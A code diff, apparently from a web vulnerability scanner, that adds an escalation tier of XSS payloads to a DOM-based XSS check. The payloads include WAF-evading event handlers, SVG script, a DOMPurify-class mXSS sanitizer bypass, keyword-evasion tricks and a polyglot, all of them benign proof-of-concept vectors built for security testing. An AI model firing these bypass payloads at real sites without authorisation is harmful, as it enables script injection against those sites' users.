@@ -136,6 +136,68 @@ def _exec_payloads_waf(gname: str, token: str) -> list[dict]:
     ]
 
 
+def _exec_payloads_advanced(gname: str, token: str) -> list[dict]:
+    """The HIGH-RESISTANCE / ALTERNATIVE-CONTEXT escalation tier — fired ONLY
+    after both the base (`_exec_payloads`) and the WAF tier (`_exec_payloads_waf`)
+    rendered without executing. These are the generic techniques a hardened,
+    real-world target (strict WAF, HTML sanitizer, unusual sink) needs — none of
+    them target-specific, all drawn from the standard public corpus (PortSwigger
+    XSS cheat sheet, OWASP filter-evasion, DOMPurify mXSS research):
+
+      - OBSCURE auto-firing event handlers that need NO user interaction and are
+        routinely missing from WAF signature sets (`onfocus`+`autofocus`,
+        `ontoggle` on `<details open>`, SVG `<animate onbegin>`, `onpageshow`,
+        media `onloadstart`). A blocklist tuned for `onerror`/`onload` misses them.
+      - SVG FOREIGN-CONTENT: the SVG parser is more lenient than the HTML parser,
+        so `<svg><script>` and `<set attributeName=...>` run where a plain
+        `<script>` is stripped.
+      - mXSS / NAMESPACE CONFUSION (the DOMPurify-class sanitizer bypass): a
+        MathML/SVG integration-point mutation (`<math><mtext>…<mglyph><style>…`)
+        that the serialize→reparse roundtrip turns back into an executing
+        `<img onerror>`. This is the only path on a sanitizer-backed target.
+      - KEYWORD EVASION: builds the handler action WITHOUT the literal token
+        `alert` (string-concat `['al'+'ert']` and regex-`.source` reconstruction),
+        defeating a naive keyword blocklist while still calling the benign
+        `(`xss`)` PoC.
+      - A context-breaking POLYGLOT (single string valid across HTML-attr /
+        HTML-text / JS-string / URL contexts), for a sink whose context is unknown
+        — the real-target workhorse when you cannot see the reflection.
+
+    Every entry stays benign and is confirmed the SAME FP-safe way — an observed
+    EXECUTION side-effect only (the instrumented `window`-global write and/or a
+    real `alert(`xss`)` dialog), never reflected text. Each is another navigation,
+    so the tier is kept bounded. `gname`/`token` are the same per-run unique pair,
+    so the global-set readback can never false-confirm on echoed source."""
+    g = gname
+    inst = f"window['{g}']='{token}'"
+    # keyword-evasion action: no literal "alert" token, still the benign xss PoC
+    evade_concat = f"window['al'+'ert'](`xss`)"
+    evade_regex = "top[/al/.source+/ert/.source](`xss`)"
+    return [
+        # autofocus+onfocus — fires with no interaction; onfocus rarely blocklisted
+        {"label": "adv-autofocus", "payload": f'"><input autofocus onfocus="{inst};{_ALERT}">'},
+        # <details open ontoggle> — ontoggle fires on the auto-open, no interaction
+        {"label": "adv-details-toggle", "payload": f'"><details open ontoggle="{inst};{_ALERT}">'},
+        # SVG <animate onbegin> — begins immediately on parse (SVG timing)
+        {"label": "adv-svg-animate", "payload": f'"><svg><animate onbegin="{inst};{_ALERT}" attributeName=x dur=1s>'},
+        # body/document onpageshow — full-document reflection sink, fires on show
+        {"label": "adv-onpageshow", "payload": f'"><body onpageshow="{inst};{_ALERT}">'},
+        # SVG foreign-content <script> — runs where the HTML parser strips <script>
+        {"label": "adv-svg-script", "payload": f'"><svg><script>{inst};{_ALERT}</script></svg>'},
+        # mXSS namespace confusion (DOMPurify-class): mutates back to <img onerror>
+        {"label": "adv-mxss-mglyph",
+         "payload": f'<math><mtext><table><mglyph><style><img src=x onerror="{inst};{_ALERT}"></style></mglyph></table></mtext></math>'},
+        # keyword-evasion: build "alert" via string concat (no literal token)
+        {"label": "adv-evade-concat", "payload": f'"><img src=x onerror="{inst};{evade_concat}">'},
+        # keyword-evasion: reconstruct via regex .source on top[]
+        {"label": "adv-evade-regex", "payload": f'"><svg onload="{inst};{evade_regex}">'},
+        # context-breaking polyglot (HTML-attr / HTML-text / JS-string / URL) —
+        # for a sink whose reflection context is unknown on a real target
+        {"label": "adv-polyglot",
+         "payload": "jaVasCript:/*-/*`/*\\`/*'/*\"/**/(/* */oNcliCk=alert(`xss`) )//%0D%0A%0d%0a//</stYle/</titLe/</teXtarEa/</scRipt/--!>\\x3csVg/<sVg/oNloAd=alert(`xss`)//>\\x3e"},
+    ]
+
+
 def _executed(snap: dict) -> bool:
     """Any observed EXECUTION side-effect -> executed. Deliberately reads ONLY the
     side-effect channels (global set / console nonce / real dialog). It never looks
@@ -229,10 +291,13 @@ def xss_dom_check(cand: dict, *, scope_gate, dom_oracle_fn) -> dict | None:
         # evaluate can never false-confirm. One unique (gname, token) for the whole
         # battery — every instrumented vector writes the same global, read back once.
         probe = {"global": gname, "expect": token}
-        # Base vectors first; the WAF-bypass tier is appended so it is only ever
-        # reached AFTER every plain vector rendered-without-executing (the loop
-        # stops at the first execution). Escalation is implicit in the ordering.
-        battery = _exec_payloads(gname, token) + _exec_payloads_waf(gname, token)
+        # Base vectors first, then the WAF-bypass tier, then the high-resistance /
+        # alternative-context tier — each appended so it is only ever reached AFTER
+        # every earlier vector rendered-without-executing (the loop stops at the
+        # first execution). Escalation is implicit in the ordering.
+        battery = (_exec_payloads(gname, token)
+                   + _exec_payloads_waf(gname, token)
+                   + _exec_payloads_advanced(gname, token))
         attempts = 0
         last_probe_url = ""
         for entry in battery:
